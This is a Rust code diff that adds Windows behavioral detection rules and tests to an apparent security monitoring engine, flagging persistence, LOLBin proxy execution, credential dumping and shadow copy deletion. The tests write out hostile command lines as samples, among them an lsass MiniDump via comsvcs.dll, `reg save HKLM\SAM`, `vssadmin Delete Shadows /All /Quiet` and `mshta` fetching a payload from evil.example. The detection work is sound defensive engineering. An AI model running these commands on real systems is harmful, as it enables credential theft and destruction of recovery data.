@@ -120,6 +120,12 @@ pub const fn rule_ids() -> &'static [&'static str] {
         "exec_from_writable_path",
         "exec_missing_exe_path",
         "exec_suspicious_args",
+        "persist.windows_registry_run",
+        "persist.windows_scheduled_task",
+        "persist.windows_service_cli",
+        "defense_evasion.windows_lolbin_proxy",
+        "cred.windows_credential_dump",
+        "impact.shadow_copy_deleted",
     ]
 }
 
@@ -138,6 +144,12 @@ pub fn default_rules() -> Vec<Box<dyn Rule>> {
         Box::new(ExecFromWritablePathRule::default()),
         Box::new(ExecMissingExePathRule),
         Box::new(ExecWithSuspiciousArgsRule::default()),
+        Box::new(WindowsRegistryRunCliRule),
+        Box::new(WindowsScheduledTaskCliRule),
+        Box::new(WindowsServiceCreateCliRule),
+        Box::new(WindowsLolbinProxyRule),
+        Box::new(WindowsCredentialDumpRule),
+        Box::new(WindowsShadowCopyDeleteRule),
     ]
 }
 
@@ -309,6 +321,311 @@ impl Rule for ExecWithSuspiciousArgsRule {
             severity: RuleSeverity::High,
             reason: format!("suspicious argv pattern: {hit}"),
         })
+    }
+}
+
+// ---------------------------------------------------------------------------
+// Windows behavioral rules
+// ---------------------------------------------------------------------------
+
+fn episode_tool_and_lower_args(episode: &Episode) -> (Vec<String>, String) {
+    let exe = episode.root.exe_path.as_deref().map_or_else(
+        || episode.root.comm.clone(),
+        |p| p.to_string_lossy().into_owned(),
+    );
+    let tools = crate::invocation::normalized_tool_names(&exe, &episode.root.args);
+    let joined = episode
+        .root
+        .args
+        .iter()
+        .skip(1)
+        .map(|s| s.to_ascii_lowercase())
+        .collect::<Vec<_>>()
+        .join(" ");
+    (tools, joined)
+}
+
+/// Fires on `reg.exe add` writing Windows Registry logon/autostart keys
+/// (`CurrentVersion\Run`, `RunOnce`, `Policies\Explorer\Run`, `Winlogon`).
+/// Read-only `reg query` invocations never fire.
+#[derive(Debug, Clone, Copy, Default)]
+pub struct WindowsRegistryRunCliRule;
+
+impl Rule for WindowsRegistryRunCliRule {
+    fn id(&self) -> &'static str {
+        "persist.windows_registry_run"
+    }
+
+    fn check(&self, episode: &Episode) -> Option<RuleHit> {
+        let (tools, args) = episode_tool_and_lower_args(episode);
+        let is_reg = tools.iter().any(|t| t == "reg");
+        if !is_reg || (!args.starts_with("add ") && !args.contains(" add ")) {
+            return None;
+        }
+        let key_hit = [
+            r"\currentversion\run",
+            r"\currentversion\runonce",
+            r"\policies\explorer\run",
+            r"\currentversion\winlogon",
+        ]
+        .into_iter()
+        .find(|k| args.contains(*k))?;
+        Some(RuleHit {
+            rule_id: self.id(),
+            severity: RuleSeverity::High,
+            reason: format!("`reg add` modified Windows logon persistence key ({key_hit})"),
+        })
+    }
+}
+
+/// Fires on `schtasks.exe /create` registering a scheduled task from the CLI.
+/// Read-only `schtasks /query` never fires.
+#[derive(Debug, Clone, Copy, Default)]
+pub struct WindowsScheduledTaskCliRule;
+
+impl Rule for WindowsScheduledTaskCliRule {
+    fn id(&self) -> &'static str {
+        "persist.windows_scheduled_task"
+    }
+
+    fn check(&self, episode: &Episode) -> Option<RuleHit> {
+        let (tools, _args) = episode_tool_and_lower_args(episode);
+        if !tools.iter().any(|t| t == "schtasks") {
+            return None;
+        }
+        let is_create = episode
+            .root
+            .args
+            .iter()
+            .skip(1)
+            .any(|a| a.eq_ignore_ascii_case("/create") || a.eq_ignore_ascii_case("-create"));
+        is_create.then(|| RuleHit {
+            rule_id: self.id(),
+            severity: RuleSeverity::High,
+            reason: "`schtasks /create` registered a Windows scheduled task".to_string(),
+        })
+    }
+}
+
+/// Fires on `sc.exe create` or PowerShell `New-Service` installing a new Windows service.
+#[derive(Debug, Clone, Copy, Default)]
+pub struct WindowsServiceCreateCliRule;
+
+impl Rule for WindowsServiceCreateCliRule {
+    fn id(&self) -> &'static str {
+        "persist.windows_service_cli"
+    }
+
+    fn check(&self, episode: &Episode) -> Option<RuleHit> {
+        let (tools, args) = episode_tool_and_lower_args(episode);
+        if tools.iter().any(|t| t == "sc") {
+            let mut ops = episode.root.args.iter().skip(1).peekable();
+            if ops.peek().is_some_and(|s| s.starts_with(r"\\")) {
+                let _ = ops.next();
+            }
+            if ops.next().is_some_and(|v| v.eq_ignore_ascii_case("create")) {
+                return Some(RuleHit {
+                    rule_id: self.id(),
+                    severity: RuleSeverity::High,
+                    reason: "`sc create` registered a new Windows SCM service".to_string(),
+                });
+            }
+        }
+        if tools.iter().any(|t| t == "powershell" || t == "pwsh") && args.contains("new-service") {
+            return Some(RuleHit {
+                rule_id: self.id(),
+                severity: RuleSeverity::High,
+                reason: "PowerShell `New-Service` registered a new Windows SCM service".to_string(),
+            });
+        }
+        None
+    }
+}
+
+/// Fires when signed Windows system binaries (`mshta`, `rundll32`, `regsvr32`,
+/// `msiexec`) proxy execution of remote URLs or inline scriptlets.
+#[derive(Debug, Clone, Copy, Default)]
+pub struct WindowsLolbinProxyRule;
+
+impl Rule for WindowsLolbinProxyRule {
+    fn id(&self) -> &'static str {
+        "defense_evasion.windows_lolbin_proxy"
+    }
+
+    fn check(&self, episode: &Episode) -> Option<RuleHit> {
+        let (tools, args) = episode_tool_and_lower_args(episode);
+        if tools.iter().any(|t| t == "mshta")
+            && ["http://", "https://", "javascript:", "vbscript:"]
+                .into_iter()
+                .any(|p| args.contains(p))
+        {
+            return Some(RuleHit {
+                rule_id: self.id(),
+                severity: RuleSeverity::High,
+                reason: "`mshta` executed a remote URL or inline scriptlet".to_string(),
+            });
+        }
+        if tools.iter().any(|t| t == "rundll32")
+            && (args.contains("javascript:") || args.contains("mshtml,runhtmlapplication"))
+        {
+            return Some(RuleHit {
+                rule_id: self.id(),
+                severity: RuleSeverity::High,
+                reason: "`rundll32` proxied scriptlet execution via `javascript:` / `mshtml`"
+                    .to_string(),
+            });
+        }
+        if tools.iter().any(|t| t == "regsvr32")
+            && (args.contains("/i:http") || args.contains("scrobj.dll"))
+        {
+            return Some(RuleHit {
+                rule_id: self.id(),
+                severity: RuleSeverity::High,
+                reason: "`regsvr32` proxied SCT scriptlet execution (`scrobj.dll` / `/i:http`)"
+                    .to_string(),
+            });
+        }
+        if tools.iter().any(|t| t == "msiexec")
+            && (args.contains("/q") || args.contains("-q"))
+            && (args.contains("http://") || args.contains("https://"))
+        {
+            return Some(RuleHit {
+                rule_id: self.id(),
+                severity: RuleSeverity::High,
+                reason: "quiet `msiexec` invoked against a remote HTTP/HTTPS package URL"
+                    .to_string(),
+            });
+        }
+        None
+    }
+}
+
+/// Fires on CLI credential-dumping invocations targeting LSASS process memory,
+/// SAM/SECURITY/SYSTEM registry hives, or Active Directory NTDS.dit (`ifm`).
+#[derive(Debug, Clone, Copy, Default)]
+pub struct WindowsCredentialDumpRule;
+
+impl Rule for WindowsCredentialDumpRule {
+    fn id(&self) -> &'static str {
+        "cred.windows_credential_dump"
+    }
+
+    fn check(&self, episode: &Episode) -> Option<RuleHit> {
+        let (tools, args) = episode_tool_and_lower_args(episode);
+        if tools.iter().any(|t| t == "rundll32")
+            && args.contains("comsvcs")
+            && args.contains("minidump")
+        {
+            return Some(RuleHit {
+                rule_id: self.id(),
+                severity: RuleSeverity::High,
+                reason: "`rundll32 comsvcs.dll MiniDump` credential dump invocation".to_string(),
+            });
+        }
+        if tools.iter().any(|t| t == "reg")
+            && (args.starts_with("save ") || args.contains(" save "))
+            && [
+                r"hklm\sam",
+                r"hklm\security",
+                r"hklm\system",
+                r"hkey_local_machine\sam",
+                r"hkey_local_machine\security",
+            ]
+            .into_iter()
+            .any(|h| args.contains(h))
+        {
+            return Some(RuleHit {
+                rule_id: self.id(),
+                severity: RuleSeverity::High,
+                reason: "`reg save` exported local account/secret registry hive (`SAM`/`SECURITY`/`SYSTEM`)".to_string(),
+            });
+        }
+        if tools.iter().any(|t| t == "ntdsutil") && args.contains("ifm") {
+            return Some(RuleHit {
+                rule_id: self.id(),
+                severity: RuleSeverity::High,
+                reason: "`ntdsutil ... ifm` Active Directory `ntds.dit` credential extraction"
+                    .to_string(),
+            });
+        }
+        if tools.iter().any(|t| {
+            matches!(
+                t.as_str(),
+                "procdump" | "procdump64" | "createdump" | "sqldumper"
+            )
+        }) && args.contains("lsass")
+        {
+            return Some(RuleHit {
+                rule_id: self.id(),
+                severity: RuleSeverity::High,
+                reason: "process memory dumper invoked targeting `lsass`".to_string(),
+            });
+        }
+        if args.contains("sekurlsa::") || args.contains("lsadump::") {
+            return Some(RuleHit {
+                rule_id: self.id(),
+                severity: RuleSeverity::High,
+                reason: "Mimikatz `sekurlsa::` / `lsadump::` credential extraction argument"
+                    .to_string(),
+            });
+        }
+        None
+    }
+}
+
+/// Fires on ransomware / destructive recovery-inhibition commands deleting
+/// Volume Shadow Copies (`vssadmin`, `wmic`, `wbadmin`) or disabling boot recovery (`bcdedit`).
+#[derive(Debug, Clone, Copy, Default)]
+pub struct WindowsShadowCopyDeleteRule;
+
+impl Rule for WindowsShadowCopyDeleteRule {
+    fn id(&self) -> &'static str {
+        "impact.shadow_copy_deleted"
+    }
+
+    fn check(&self, episode: &Episode) -> Option<RuleHit> {
+        let (tools, args) = episode_tool_and_lower_args(episode);
+        if tools.iter().any(|t| t == "vssadmin")
+            && ((args.contains("delete") && args.contains("shadows"))
+                || (args.contains("resize") && args.contains("shadowstorage")))
+        {
+            return Some(RuleHit {
+                rule_id: self.id(),
+                severity: RuleSeverity::High,
+                reason: "`vssadmin` deleted or shrank Volume Shadow Copies".to_string(),
+            });
+        }
+        if tools.iter().any(|t| t == "wmic")
+            && args.contains("shadowcopy")
+            && args.contains("delete")
+        {
+            return Some(RuleHit {
+                rule_id: self.id(),
+                severity: RuleSeverity::High,
+                reason: "`wmic shadowcopy delete` removed Volume Shadow Copies".to_string(),
+            });
+        }
+        if tools.iter().any(|t| t == "wbadmin")
+            && args.contains("delete")
+            && (args.contains("catalog") || args.contains("backup"))
+        {
+            return Some(RuleHit {
+                rule_id: self.id(),
+                severity: RuleSeverity::High,
+                reason: "`wbadmin delete` destroyed Windows backup catalog/state".to_string(),
+            });
+        }
+        if tools.iter().any(|t| t == "bcdedit")
+            && ((args.contains("recoveryenabled") && args.contains("no"))
+                || (args.contains("bootstatuspolicy") && args.contains("ignoreallfailures")))
+        {
+            return Some(RuleHit {
+                rule_id: self.id(),
+                severity: RuleSeverity::High,
+                reason: "`bcdedit` disabled Windows automatic boot recovery".to_string(),
+            });
+        }
+        None
     }
 }
 
@@ -581,5 +898,154 @@ mod tests {
             RuleSeverity::High,
         );
         assert!(r.check(&make_exec_comm("x", vec!["x"], None)).is_none());
+    }
+
+    #[test]
+    fn windows_behavioral_rules_fire_on_attacks_and_ignore_benign_queries() {
+        let rules = default_rules();
+        let ids_for = |exe: &str, argv: Vec<&str>| -> Vec<&'static str> {
+            let ep = make_exec(argv, Some(exe));
+            evaluate_all(&rules, &ep)
+                .into_iter()
+                .map(|h| h.rule_id)
+                .collect()
+        };
+
+        // 1. Shadow copy deletion fires; `vssadmin list shadows` does NOT.
+        assert!(
+            ids_for(
+                r"C:\Windows\System32\vssadmin.exe",
+                vec!["vssadmin.exe", "Delete", "Shadows", "/All", "/Quiet"]
+            )
+            .contains(&"impact.shadow_copy_deleted")
+        );
+        assert!(
+            !ids_for(
+                r"C:\Windows\System32\vssadmin.exe",
+                vec!["vssadmin.exe", "list", "shadows"]
+            )
+            .contains(&"impact.shadow_copy_deleted")
+        );
+
+        // 2. Credential dump (`comsvcs.dll MiniDump` and `reg save HKLM\SAM`) fires; `reg query` does NOT.
+        assert!(
+            ids_for(
+                r"C:\Windows\System32\rundll32.exe",
+                vec![
+                    "rundll32.exe",
+                    r"C:\Windows\System32\comsvcs.dll",
+                    "MiniDump",
+                    "624",
+                    r"C:\Temp\lsass.dmp",
+                    "full"
+                ]
+            )
+            .contains(&"cred.windows_credential_dump")
+        );
+        assert!(
+            ids_for(
+                r"C:\Windows\System32\reg.exe",
+                vec!["reg.exe", "save", r"HKLM\SAM", r"C:\Temp\sam.hiv"]
+            )
+            .contains(&"cred.windows_credential_dump")
+        );
+        assert!(
+            !ids_for(
+                r"C:\Windows\System32\reg.exe",
+                vec!["reg.exe", "query", r"HKLM\SAM"]
+            )
+            .contains(&"cred.windows_credential_dump")
+        );
+
+        // 3. LOLBin proxy (`mshta https://...`) fires; benign local `msiexec /i app.msi` does NOT.
+        assert!(
+            ids_for(
+                r"C:\Windows\System32\mshta.exe",
+                vec!["mshta.exe", "https://evil.example/payload.hta"]
+            )
+            .contains(&"defense_evasion.windows_lolbin_proxy")
+        );
+        assert!(
+            !ids_for(
+                r"C:\Windows\System32\msiexec.exe",
+                vec!["msiexec.exe", "/i", r"C:\Installers\legit.msi"]
+            )
+            .contains(&"defense_evasion.windows_lolbin_proxy")
+        );
+    }
+
+    #[test]
+    fn windows_autostart_cli_rules_fire_on_creates_and_ignore_queries() {
+        let rules = default_rules();
+        let ids_for = |exe: &str, argv: Vec<&str>| -> Vec<&'static str> {
+            let ep = make_exec(argv, Some(exe));
+            evaluate_all(&rules, &ep)
+                .into_iter()
+                .map(|h| h.rule_id)
+                .collect()
+        };
+
+        // 4. Autostart CLI (`reg add ...\Run`, `schtasks /create`, `sc create`) fires; queries do NOT.
+        assert!(
+            ids_for(
+                r"C:\Windows\System32\reg.exe",
+                vec![
+                    "reg.exe",
+                    "add",
+                    r"HKCU\Software\Microsoft\Windows\CurrentVersion\Run",
+                    "/v",
+                    "Updater",
+                    "/d",
+                    r"C:\Users\Public\u.exe"
+                ]
+            )
+            .contains(&"persist.windows_registry_run")
+        );
+        assert!(
+            !ids_for(
+                r"C:\Windows\System32\reg.exe",
+                vec![
+                    "reg.exe",
+                    "query",
+                    r"HKCU\Software\Microsoft\Windows\CurrentVersion\Run"
+                ]
+            )
+            .contains(&"persist.windows_registry_run")
+        );
+        assert!(
+            ids_for(
+                r"C:\Windows\System32\schtasks.exe",
+                vec![
+                    "schtasks.exe",
+                    "/Create",
+                    "/TN",
+                    "Maint",
+                    "/TR",
+                    "cmd.exe /c whoami",
+                    "/SC",
+                    "ONLOGON"
+                ]
+            )
+            .contains(&"persist.windows_scheduled_task")
+        );
+        assert!(
+            !ids_for(
+                r"C:\Windows\System32\schtasks.exe",
+                vec!["schtasks.exe", "/query"]
+            )
+            .contains(&"persist.windows_scheduled_task")
+        );
+        assert!(
+            ids_for(
+                r"C:\Windows\System32\sc.exe",
+                vec![
+                    "sc.exe",
+                    "create",
+                    "EvilSvc",
+                    r"binPath= C:\Users\Public\svc.exe"
+                ]
+            )
+            .contains(&"persist.windows_service_cli")
+        );
     }
 }
